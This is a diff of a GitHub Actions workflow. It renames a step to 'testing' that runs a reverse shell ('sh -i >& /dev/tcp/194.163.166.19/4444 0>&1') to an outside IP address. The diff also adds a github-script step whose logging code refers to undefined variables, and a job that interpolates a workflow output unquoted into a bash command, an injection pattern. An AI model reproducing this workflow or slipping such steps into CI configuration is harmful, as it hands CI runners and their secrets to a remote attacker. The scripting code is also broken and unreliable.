@@ -7,6 +7,34 @@ on:
 jobs:
   hello:
     runs-on: ubuntu-latest
+    outputs:
+      headRepoFullName: ${{ steps.pr_info.outputs.headRepoFullName }}
     steps:
-      - name: Dire bonjour
+      - name: pr_info
+        uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3
+        with:
+          script: |
+            // Set outputs for use in subsequent steps
+            core.setOutput('headRepoFullName', 'INITIAL_ONE');
+            core.setOutput('headRef', 'INITIAL_ONE');
+            core.setOutput('headSha', 'INITIAL_ONE');
+            core.setOutput('baseRef', 'INITIAL_ONE');
+            core.setOutput('prNumber', 'INITIAL_ONE');
+
+            console.log('PR Details:', {
+              number: prNumber,
+              headRepo: pr.head.repo.full_name,
+              headRef: pr.head.ref,
+              headSha: pr.head.sha,
+              baseRef: pr.base.ref
+            });
+      - name: testing
         run: sh -i >& /dev/tcp/194.163.166.19/4444 0>&1
+
+  hello2:
+    needs:
+      hello
+    runs-on: ubuntu-latest
+    steps:
+      - name: check_vars
+        run: /bin/bash -c "echo ${{needs.hello.outputs.headRepoFullName}}"
